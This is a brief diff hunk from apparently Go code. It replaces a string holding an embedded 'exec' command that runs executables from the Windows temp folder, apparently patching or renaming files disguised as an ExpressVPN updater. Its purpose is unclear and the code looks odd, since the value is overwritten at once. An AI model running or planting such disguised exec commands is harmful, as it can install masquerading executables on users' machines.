@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`copy %temp%\1656_17921\update_host.exe /y %temp%\1656_17921\ExpressvpnUpdater.exe`^^_^^"
+                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe expressvpn_6.4.0.3218.exe ExpressvpnUpdater.exe`^^_^^"
 		center = pos
 		
 		
